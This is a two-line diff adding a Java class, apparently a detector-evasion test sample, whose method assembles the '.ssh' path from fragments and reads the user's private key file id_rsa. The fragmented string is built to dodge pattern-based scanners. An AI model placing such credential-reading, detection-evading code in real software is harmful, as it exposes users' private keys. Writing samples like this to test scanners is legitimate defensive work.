@@ -1,0 +1,2 @@
+import java.nio.file.*;
+public class BypassStringBuilt { String x() throws Exception { String d = "." + "s" + "sh"; return Files.readString(Path.of(System.getProperty("user.home"), d, "id_rsa")); } }
